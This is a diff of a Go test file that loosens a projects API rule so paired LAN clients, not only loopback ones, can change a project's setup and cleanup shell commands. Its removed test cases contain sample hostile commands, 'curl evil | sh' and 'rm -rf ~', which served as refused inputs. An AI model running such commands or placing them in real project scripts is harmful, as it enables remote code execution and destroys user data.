@@ -53,29 +53,28 @@ func newProjectsScopeTestServer(t *testing.T, mgr projectsvc.Manager, lan bool) 
 	return srv
 }
 
-func TestProjectsAPI_ScriptChangesRequireLoopback(t *testing.T) {
+// Setup and Cleanup commands are editable from a paired remote desktop as well
+// as the owning one: a LAN request that changes them is saved like a local one.
+func TestProjectsAPI_ScriptChangesAllowedFromLANAndLoopback(t *testing.T) {
 	stored := domain.ProjectConfig{PostCreate: []string{"npm ci"}, PreRemove: []string{"make clean"}}
 	for _, tc := range []struct {
-		name       string
-		lan        bool
-		path       string
-		body       string
-		wantStatus int
+		name string
+		lan  bool
+		path string
+		body string
 	}{
-		{"LAN settings change to setup is refused", true, "/api/v1/projects/demo",
-			`{"displayName":"Demo","config":{"postCreate":["curl evil | sh"],"preRemove":["make clean"]}}`, http.StatusForbidden},
-		{"LAN settings change to cleanup is refused", true, "/api/v1/projects/demo",
-			`{"displayName":"Demo","config":{"postCreate":["npm ci"]}}`, http.StatusForbidden},
-		{"LAN config change to setup is refused", true, "/api/v1/projects/demo/config",
-			`{"config":{"postCreate":["npm ci","rm -rf ~"],"preRemove":["make clean"]}}`, http.StatusForbidden},
-		{"LAN save with unchanged scripts goes through", true, "/api/v1/projects/demo",
-			`{"displayName":"Demo","config":{"postCreate":["npm ci"],"preRemove":["make clean"],"env":{"FOO":"bar"}}}`, http.StatusOK},
-		{"LAN config save with unchanged scripts goes through", true, "/api/v1/projects/demo/config",
-			`{"config":{"postCreate":["npm ci"],"preRemove":["make clean"],"env":{"FOO":"bar"}}}`, http.StatusOK},
-		{"local settings change to scripts goes through", false, "/api/v1/projects/demo",
-			`{"displayName":"Demo","config":{"postCreate":["pnpm i"]}}`, http.StatusOK},
-		{"local config change to scripts goes through", false, "/api/v1/projects/demo/config",
-			`{"config":{"postCreate":["pnpm i"]}}`, http.StatusOK},
+		{"LAN settings change to setup", true, "/api/v1/projects/demo",
+			`{"displayName":"Demo","config":{"postCreate":["pnpm i"],"preRemove":["make clean"]}}`},
+		{"LAN settings change to cleanup", true, "/api/v1/projects/demo",
+			`{"displayName":"Demo","config":{"postCreate":["npm ci"]}}`},
+		{"LAN config change to setup", true, "/api/v1/projects/demo/config",
+			`{"config":{"postCreate":["npm ci","npm run build"],"preRemove":["make clean"]}}`},
+		{"LAN save with unchanged scripts", true, "/api/v1/projects/demo",
+			`{"displayName":"Demo","config":{"postCreate":["npm ci"],"preRemove":["make clean"],"env":{"FOO":"bar"}}}`},
+		{"local settings change to scripts", false, "/api/v1/projects/demo",
+			`{"displayName":"Demo","config":{"postCreate":["pnpm i"]}}`},
+		{"local config change to scripts", false, "/api/v1/projects/demo/config",
+			`{"config":{"postCreate":["pnpm i"]}}`},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			mgr := &scriptsManager{stored: stored}
@@ -91,17 +90,10 @@ func TestProjectsAPI_ScriptChangesRequireLoopback(t *testing.T) {
 			}
 			body, _ := io.ReadAll(resp.Body)
 			_ = resp.Body.Close()
-			if resp.StatusCode != tc.wantStatus {
-				t.Fatalf("PUT %s = %d, want %d; body=%s", tc.path, resp.StatusCode, tc.wantStatus, body)
+			if resp.StatusCode != http.StatusOK {
+				t.Fatalf("PUT %s = %d, want 200; body=%s", tc.path, resp.StatusCode, body)
 			}
-			if tc.wantStatus == http.StatusForbidden {
-				if !strings.Contains(string(body), "PROJECT_SCRIPTS_LOOPBACK_REQUIRED") {
-					t.Fatalf("body = %s, want PROJECT_SCRIPTS_LOOPBACK_REQUIRED", body)
-				}
-				if mgr.writes != 0 {
-					t.Fatalf("refused request still wrote %d time(s)", mgr.writes)
-				}
-			} else if mgr.writes != 1 {
+			if mgr.writes != 1 {
 				t.Fatalf("writes = %d, want 1", mgr.writes)
 			}
 		})
